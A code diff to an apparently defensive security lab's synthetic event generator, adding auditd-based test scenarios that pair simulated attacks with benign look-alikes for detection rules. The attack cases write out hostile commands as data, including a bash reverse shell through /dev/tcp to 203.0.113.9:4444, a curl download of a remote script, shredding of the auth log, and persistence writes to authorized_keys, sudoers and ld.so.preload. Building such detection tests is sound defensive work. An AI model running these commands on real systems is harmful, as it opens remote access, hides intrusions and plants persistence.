@@ -22,6 +22,7 @@ import urllib.parse
 import urllib.request
 from datetime import datetime, time, timedelta, timezone
 
+from . import auditd, runtime_rules
 from .db import iso, utcnow
 
 EMPLOYEES = ["alice", "bob", "carol", "dave", "erin", "frank", "grace", "heidi"]
@@ -925,12 +926,178 @@ for _n, (_category, (_bad, _bad_text, _good, _good_text)) in enumerate(_CRS_CASE
         "malicious": False, "expected": {}, "crs": _category, "lookalike_of": _rule, "description": _good_text}
 
 
+# --- Runtime detections on auditd (watchpost/runtime_rules.py) and their look-alikes. Kept apart like the CRS
+# scenarios: their rules exist only where runtime detection has been turned on. The events are made from auditd
+# records by the real parser, so the lab tests the same fields a server would send.
+
+_UNSET = 4294967295
+_NAMES = {0: "root", 33: "www-data", 1000: "deploy", _UNSET: "unset"}
+
+
+def _audit_value(text):
+    """A record value as auditd writes it: quoted, or hex when it holds a quote."""
+    return text.encode().hex().upper() if '"' in text else f'"{text}"'
+
+
+def _syscall(number, exe, uid, auid, euid, pid, key):
+    ses = _UNSET if auid == _UNSET else 7
+    return (f'arch=c000003e syscall={number} success=yes exit=0 ppid={pid - 1} pid={pid} auid={auid} uid={uid} '
+            f'euid={euid} ses={ses} tty=(none) comm="{exe.rsplit("/", 1)[-1][:15]}" exe="{exe}" key="{key}"')
+
+
+def _enriched(uid, auid, euid):
+    return f'\x1dUID="{_NAMES[uid]}" AUID="{_NAMES[auid]}" EUID="{_NAMES[euid]}"'
+
+
+def _run(exe, args, uid=0, auid=_UNSET, euid=None):
+    """One program start: its SYSCALL and EXECVE records."""
+    euid = uid if euid is None else euid
+
+    def records(pid):
+        argv = " ".join(f"a{i}={_audit_value(a)}" for i, a in enumerate(args))
+        return [("SYSCALL", _syscall(59, exe, uid, auid, euid, pid, "wp_exec") + " items=0" + _enriched(uid, auid, euid)),
+                ("EXECVE", f"argc={len(args)} {argv}")]
+    return records
+
+
+def _write(exe, path, key, uid=0, auid=1000, created=True):
+    """One file opened for writing: created, or changed where it was."""
+    def records(pid):
+        parent = path.rsplit("/", 1)[0] + "/"
+        kind = "CREATE" if created else "NORMAL"
+        return [("SYSCALL", _syscall(257, exe, uid, auid, uid, pid, key) + " a2=241 items=2" + _enriched(uid, auid, uid)),
+                ("PATH", f'item=0 name="{parent}" nametype=PARENT'), ("PATH", f'item=1 name="{path}" nametype={kind}')]
+    return records
+
+
+def _module(name, auid):
+    def records(pid):
+        return [("SYSCALL", _syscall(313, "/usr/bin/kmod", 0, auid, 0, pid, "wp_kernel_modules") + " items=0"
+                 + _enriched(0, auid, 0)), ("KERN_MODULE", f'name="{name}"')]
+    return records
+
+
+def _service(kind, unit):
+    def records(pid):
+        return [(kind, f"pid=1 uid=0 auid={_UNSET} ses={_UNSET} msg='unit={unit} comm=\"systemd\" "
+                       f"exe=\"/usr/lib/systemd/systemd\" res=success'")]
+    return records
+
+
+def _audit_scenario(name, actions):
+    """A builder of events from auditd records, one action every 20 seconds."""
+    def build(day, rng):
+        start, events = _at(day, 13, 10), []
+        for i, action in enumerate(actions):
+            stamp = (start + timedelta(seconds=20 * i)).timestamp()
+            lines = [f"node=web01 type={kind} msg=audit({stamp:.3f}:{1000 + i}): {body}"
+                     for kind, body in action(4100 + 10 * i)]
+            event = auditd.build_event([auditd.parse_line(line) for line in lines], f"demo:{name}", "web01")
+            runtime_rules.add_unit(event, event["raw"])
+            event.update(source=f"demo:{name}", src_ip="10.0.0.10", dest_ip="10.0.0.10",
+                         message=f"[SYNTHETIC] {event['message']}")
+            events.append(event)
+        return events
+    return build
+
+
+_SH, _DASH, _BASH = "/bin/sh", "/usr/bin/dash", "/usr/bin/bash"
+_TEE, _DPKG = "/usr/bin/tee", "/usr/bin/dpkg"
+
+# rule: (subject of the alert, attack actions, what it is, look-alike actions, what they are)
+_RUNTIME_CASES = {
+    "service_shell": (
+        _DASH, [_run(_DASH, [_SH, "-c", "id"], uid=33)], "The web server account starts a shell.",
+        [_run(_DASH, [_SH, "-c", "backup.sh"], uid=0, auid=1000),
+         _run(_DASH, [_SH, "-c", "php artisan schedule:run"], uid=33, auid=33)],
+        "An administrator runs a shell, and the web account's own cron job runs one."),
+    "service_tool": (
+        "/usr/bin/curl", [_run("/usr/bin/curl", ["curl", "-s", "http://203.0.113.9/x.sh"], uid=33)],
+        "The web server account downloads a script.",
+        [_run("/usr/bin/convert-im6.q16", ["convert", "a.png", "b.jpg"], uid=33),
+         _run("/usr/bin/curl", ["curl", "https://example.com/"], uid=1000, auid=1000)],
+        "The web server resizes an image, and a person uses curl."),
+    "service_sudo": (
+        "/usr/bin/sudo", [_run("/usr/bin/sudo", ["sudo", "id"], uid=33, euid=0)],
+        "The web server account runs sudo.",
+        [_run("/usr/bin/sudo", ["sudo", "apt", "update"], uid=1000, auid=1000, euid=0)],
+        "An administrator runs sudo."),
+    "temp_execution": (
+        "/tmp/.x/kworker", [_run("/tmp/.x/kworker", ["/tmp/.x/kworker"], uid=33)],
+        "A program dropped in /tmp is run.",
+        [_run(_DASH, [_SH, "/tmp/apt-dpkg-install-k2/01-tzdata.config"]),
+         _run("/usr/bin/ls", ["ls", "/tmp/"], uid=1000, auid=1000)],
+        "apt runs a package's setup script, and a person lists /tmp."),
+    "reverse_shell": (
+        _BASH, [_run(_BASH, ["bash", "-c", "bash -i >& /dev/tcp/203.0.113.9/4444 0>&1"], uid=33)],
+        "A shell is sent to another machine through /dev/tcp.",
+        [_run("/usr/bin/nc.openbsd", ["nc", "-zv", "10.0.0.20", "22"], uid=1000, auid=1000),
+         _run("/usr/bin/grep", ["grep", "/dev/tcp/", "/var/www/app.php"], uid=1000, auid=1000)],
+        "A port check with netcat, and a search for the /dev/tcp text."),
+    "log_tampering": (
+        "/usr/bin/shred", [_run("/usr/bin/shred", ["shred", "-u", "/var/log/auth.log"], auid=1000)],
+        "The authentication log is shredded.",
+        [_run("/usr/bin/tail", ["tail", "/var/log/auth.log"], auid=1000),
+         _run("/usr/bin/rm", ["rm", "/tmp/app.log"], auid=1000)],
+        "A person reads a log and removes a temporary file."),
+    "security_tool_stopped": (
+        "auditd", [_service("SERVICE_STOP", "auditd")], "The audit daemon is stopped and stays stopped.",
+        [_service("SERVICE_STOP", "rsyslog"), _service("SERVICE_START", "rsyslog"), _service("SERVICE_STOP", "nginx")],
+        "rsyslog restarts during an upgrade, and the web server stops."),
+    "ssh_authorized_keys": (
+        "/home/deploy/.ssh/authorized_keys",
+        [_write(_BASH, "/home/deploy/.ssh/authorized_keys", "wp_ssh_keys", created=False)],
+        "A key is appended to authorized_keys.",
+        [_write("/usr/bin/ssh", "/home/deploy/.ssh/known_hosts", "wp_ssh_keys", created=False)],
+        "ssh records a new host key."),
+    "cron_change": (
+        "/etc/cron.d/update", [_write(_BASH, "/etc/cron.d/update", "wp_cron")], "A cron job is added by hand.",
+        [_write(_DPKG, "/etc/cron.d/sysstat", "wp_cron")], "The package manager installs a cron job."),
+    "systemd_persistence": (
+        "/etc/systemd/system/netsync.service",
+        [_write(_TEE, "/etc/systemd/system/netsync.service", "wp_systemd")], "A service file is written by hand.",
+        [_write(_DPKG, "/usr/lib/systemd/system/nginx.service", "wp_systemd")],
+        "The package manager installs a service."),
+    "sudo_policy_change": (
+        "/etc/sudoers.d/90-app", [_write(_TEE, "/etc/sudoers.d/90-app", "wp_sudo_policy")],
+        "A sudoers file is written by hand.",
+        [_write(_DPKG, "/etc/sudoers.d/README", "wp_sudo_policy")], "The package manager installs a sudoers file."),
+    "auth_config_change": (
+        "/etc/pam.d/sshd", [_write(_TEE, "/etc/pam.d/sshd", "wp_security_config", created=False)],
+        "The PAM settings of sshd are edited.",
+        [_write("/usr/sbin/pam-auth-update", "/etc/pam.d/common-auth", "wp_security_config", created=False)],
+        "pam-auth-update rewrites the PAM settings."),
+    "identity_file_write": (
+        "/etc/passwd", [_write(_TEE, "/etc/passwd", "wp_identity", created=False)],
+        "/etc/passwd is appended to directly.",
+        [_write("/usr/sbin/useradd", "/etc/passwd", "wp_identity", created=False)], "useradd adds an account."),
+    "loader_preload": (
+        "/etc/ld.so.preload", [_write(_TEE, "/etc/ld.so.preload", "wp_loader_persistence")],
+        "A library is set to load into every program.",
+        [_write(_TEE, "/etc/ld.so.conf.d/app.conf", "wp_loader_persistence")], "A library folder is registered."),
+    "kernel_module_load": (
+        "rootkit", [_module("rootkit", 1000)], "A person's session loads a kernel module.",
+        [_module("nf_conntrack", _UNSET)], "A module is loaded at boot."),
+}
+
+RUNTIME_SCENARIOS = {}
+for _n, (_short, (_subject, _bad, _bad_text, _good, _good_text)) in enumerate(_RUNTIME_CASES.items()):
+    _rule = f"runtime_{_short}"
+    _techniques = [t["id"] for t in runtime_rules.BY_ID[_rule]["techniques"]]
+    RUNTIME_SCENARIOS[f"{_rule}_attack"] = {
+        "build": _audit_scenario(f"{_rule}_attack", _bad), "malicious": True, "runtime": _rule,
+        "expected": {_rule: f"web01|{_subject}"}, "techniques": _techniques, "description": _bad_text}
+    RUNTIME_SCENARIOS[f"{_rule}_lookalike"] = {
+        "build": _audit_scenario(f"{_rule}_lookalike", _good), "malicious": False, "runtime": _rule,
+        "expected": {}, "lookalike_of": _rule, "resembles": _techniques, "description": _good_text}
+
+
 def build(scenario_names=None, seed=7, now=None):
     """Return {scenario: [events]} for the requested scenarios (default: the demo dataset)."""
     rng = random.Random(seed)
     day = demo_day(now)
     names = scenario_names or DEMO_SCENARIOS
-    known = {**SCENARIOS, **CRS_SCENARIOS}
+    known = {**SCENARIOS, **CRS_SCENARIOS, **RUNTIME_SCENARIOS}
     unknown = [n for n in names if n not in known]
     if unknown:
         raise ValueError(f"unknown scenario(s): {', '.join(unknown)}")
@@ -964,7 +1131,7 @@ def main(argv=None):
     args = parser.parse_args(argv)
 
     if args.list:
-        for name, spec in {**SCENARIOS, **CRS_SCENARIOS}.items():
+        for name, spec in {**SCENARIOS, **CRS_SCENARIOS, **RUNTIME_SCENARIOS}.items():
             print(f"{name:22} {'malicious' if spec['malicious'] else 'benign':9}  {spec['description']}")
         return 0
 
@@ -973,9 +1140,9 @@ def main(argv=None):
 
     if args.out:
         with open(args.out, "w") as handle:
-            for events in batches.values():
+            for name, events in batches.items():
                 for event in events:
-                    handle.write(json.dumps(event) + "\n")
+                    handle.write((event["raw"] if name in RUNTIME_SCENARIOS else json.dumps(event)) + "\n")
         print(f"wrote {sum(map(len, batches.values()))} synthetic events to {args.out}")
         return 0
 
@@ -993,10 +1160,16 @@ def main(argv=None):
 
     opener = urllib.request.build_opener(NoIngestRedirect)
     for name, events in batches.items():
-        body = json.dumps({"source": f"demo:{name}", "synthetic": True, "events": events}).encode()
+        if name in RUNTIME_SCENARIOS:   # auditd records: the JSON format has no process fields
+            query = urllib.parse.urlencode({"format": "auditd", "source": f"demo:{name}", "synthetic": 1})
+            path, kind = f"/api/ingest/upload?{query}", "text/plain"
+            body = "\n".join(e["raw"] for e in events).encode()
+        else:
+            path, kind = "/api/ingest", "application/json"
+            body = json.dumps({"source": f"demo:{name}", "synthetic": True, "events": events}).encode()
         request = urllib.request.Request(
-            args.url.rstrip("/") + "/api/ingest", data=body, method="POST",
-            headers={"Content-Type": "application/json", "Authorization": f"Bearer {token}"},
+            args.url.rstrip("/") + path, data=body, method="POST",
+            headers={"Content-Type": kind, "Authorization": f"Bearer {token}"},
         )
         try:
             with opener.open(request, timeout=30) as response:
